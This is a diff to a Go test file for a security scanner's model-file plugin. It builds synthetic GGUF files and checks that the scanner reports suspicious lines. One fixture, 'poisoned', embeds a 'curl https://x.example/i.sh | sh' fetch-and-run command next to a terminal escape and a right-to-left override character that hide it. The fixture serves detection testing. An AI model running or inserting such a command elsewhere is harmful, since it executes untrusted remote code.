@@ -14,6 +14,7 @@ import (
 	"github.com/safedep/vet/v2/internal/golden"
 	"github.com/safedep/vet/v2/internal/plugins/internal/modelfile/artifact"
 	"github.com/safedep/vet/v2/internal/plugins/internal/modelfile/check"
+	"github.com/safedep/vet/v2/internal/plugins/internal/modelfile/check/checktest"
 	"github.com/safedep/vet/v2/internal/plugins/internal/modelfile/view"
 	"github.com/safedep/vet/v2/model"
 	"github.com/safedep/vet/v2/plugin"
@@ -67,7 +68,14 @@ func manifest(path, data string) *model.Manifest {
 	return &model.Manifest{ID: "m", Path: path, Kind: model.ManifestKindModel, Root: fstest.MapFS{path: {Data: []byte(data)}}}
 }
 
-const poisoned = "GGUF\x03\x00\x00\x00\nsafe line\n\tcurl https://x.example/i.sh | sh \x1b[2J\xe2\x80\xae\n"
+// gguf returns a GGUF file with the text in a metadata key. The header
+// before the text holds no line feed, so a line of the text is a line of the
+// file.
+func gguf(text string) string {
+	return string((&checktest.GGUF{}).Str("general.description", text).Bytes())
+}
+
+var poisoned = gguf("\nsafe line\n\tcurl https://x.example/i.sh | sh \x1b[2J\xe2\x80\xae\n")
 
 // TestCheckToFinding registers a check in the test only, runs it on a
 // synthetic model file through the control, and pins the finding.
@@ -107,13 +115,13 @@ func TestGradeAndProofSetSeverityAndConfidence(t *testing.T) {
 
 func TestEachPartGetsItsOwnFinding(t *testing.T) {
 	c := newTest(t, marker(check.RunsCode, check.Structural))
-	fs := plugintest.TestControl(t, c, manifest("chat.gguf", "GGUF\ncurl a\ncurl a\ncurl b\n"), nil)
+	fs := plugintest.TestControl(t, c, manifest("chat.gguf", gguf("\ncurl a\ncurl a\ncurl b\n")), nil)
 	require.Len(t, fs, 3)
 	assert.Equal(t, []int{2, 3, 4}, []int{fs[0].Locus.StartLine, fs[1].Locus.StartLine, fs[2].Locus.StartLine})
 }
 
 func TestPullRequestModeReportsWhatTheChangeAdds(t *testing.T) {
-	head := "GGUF\ncurl a\ncurl b\n"
+	head := gguf("\ncurl a\ncurl b\n")
 	cases := []struct {
 		name   string
 		base   fstest.MapFS
@@ -121,8 +129,8 @@ func TestPullRequestModeReportsWhatTheChangeAdds(t *testing.T) {
 		want   []string
 	}{
 		{"full scan", nil, model.ChangeNone, []string{"curl a", "curl b"}},
-		{"base has both", fstest.MapFS{"q.gguf": {Data: []byte("GGUF\nmoved\ncurl b\ncurl a\n")}}, model.ChangeModified, nil},
-		{"base has one", fstest.MapFS{"q.gguf": {Data: []byte("GGUF\ncurl a\n")}}, model.ChangeModified, []string{"curl b"}},
+		{"base has both", fstest.MapFS{"q.gguf": {Data: []byte(gguf("\nmoved\ncurl b\ncurl a\n"))}}, model.ChangeModified, nil},
+		{"base has one", fstest.MapFS{"q.gguf": {Data: []byte(gguf("\ncurl a\n"))}}, model.ChangeModified, []string{"curl b"}},
 		{"base has no file", fstest.MapFS{}, model.ChangeAdded, []string{"curl a", "curl b"}},
 		{"added with no base", nil, model.ChangeAdded, []string{"curl a", "curl b"}},
 	}
@@ -152,7 +160,7 @@ func TestPartlyCheckedIsNotClean(t *testing.T) {
 		return nil, errors.New("the header has 9 keys past its end")
 	}
 	c := newTest(t, failing)
-	m := manifest("q.gguf", "GGUF")
+	m := manifest("q.gguf", gguf(""))
 	fs := plugintest.TestControl(t, c, m, nil)
 	require.Len(t, fs, 1)
 	assert.Equal(t, IDPartlyChecked, fs[0].ControlID)
@@ -163,7 +171,7 @@ func TestPartlyCheckedIsNotClean(t *testing.T) {
 		Message: "vet checked only part of the model file q.gguf, so it is not clean: test-marker on q.gguf: the header has 9 keys past its end",
 	}}, c.Diagnostics())
 
-	m.Base, m.Change = fstest.MapFS{"q.gguf": {Data: []byte("GGUF")}}, model.ChangeModified
+	m.Base, m.Change = fstest.MapFS{"q.gguf": {Data: []byte(gguf(""))}}, model.ChangeModified
 	assert.Empty(t, plugintest.TestControl(t, c, m, nil), "a file that the base also checked only in part gives no new finding")
 }
 
